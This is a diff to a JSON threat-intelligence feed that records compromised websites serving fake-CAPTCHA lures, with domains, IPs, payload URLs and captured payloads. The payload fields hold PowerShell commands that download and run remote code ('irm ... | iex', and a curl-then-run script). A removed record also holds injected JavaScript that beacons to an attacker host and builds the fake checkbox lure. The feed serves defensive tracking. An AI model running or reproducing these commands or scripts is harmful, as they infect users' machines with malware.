@@ -1,5 +1,68 @@
 [
   {
+    "UrlDomain": "lcinform.fr",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/374ccd64802eab8e"
+    ],
+    "IP": [
+      "54.36.91.62"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/374ccd64802eab8e'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/374ccd64802eab8e"
+    ],
+    "ReportId": "cmxgymrn304970oml0v37x6ub",
+    "ScannedAt": "2026-12-10T02:50:55.034000+00:00"
+  },
+  {
+    "UrlDomain": "parcelasenchile.cl",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "162.241.61.254"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxgym7ja047q0oml1n3pmgml",
+    "ScannedAt": "2026-12-10T02:50:28.964000+00:00"
+  },
+  {
+    "UrlDomain": "apartmanineum.asabanka.ba",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "195.130.35.141"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxgylygk04720omla3hbw4qf",
+    "ScannedAt": "2026-12-10T02:50:17.206000+00:00"
+  },
+  {
     "UrlDomain": "siebercomputerconsulting.com",
     "DeliveryUrl": [
       "ter.megerebete.click",
@@ -10495,41 +10558,5 @@
     ],
     "ReportId": "cmx6z7bhr0dnl0oml6ifg6cl5",
     "ScannedAt": "2026-12-03T03:09:12.132000+00:00"
-  },
-  {
-    "UrlDomain": "www.maruthiclient.shipcube.com",
-    "DeliveryUrl": [
-      "vendor-application.com",
-      "delivery-js-static.com",
-      "document.head.appendchild"
-    ],
-    "PayloadUrl": [
-      "https://vendor-application.com/sCneA",
-      "https://delivery-js-static.com"
-    ],
-    "IP": [
-      "68.66.229.60"
-    ],
-    "Related": [
-      {
-        "Value": "https://delivery-js-static.com/e.js?_=1796266520174",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://delivery-js-static.com/api/js/beacon/35851b89778e5596?event=visit&amp;note=&amp;page=https%3a%2f%2fwww.maruthiclient.shipcube.com%2flogin&amp;ref=&amp;_=1796266522507",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://delivery-js-static.com/api/js/beacon/35851b89778e5596?event=click&amp;note=&amp;page=https%3a%2f%2fwww.maruthiclient.shipcube.com%2flogin&amp;ref=&amp;_=1796266524675",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/sCneA';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i",
-    "ResolvedDownloadUrl": [
-      "https://vendor-application.com/sCneA",
-      "https://delivery-js-static.com"
-    ],
-    "ReportId": "cmx6ypwnr0dkc0oml6lass6cj",
-    "ScannedAt": "2026-12-03T02:55:39.751000+00:00"
   }
 ]
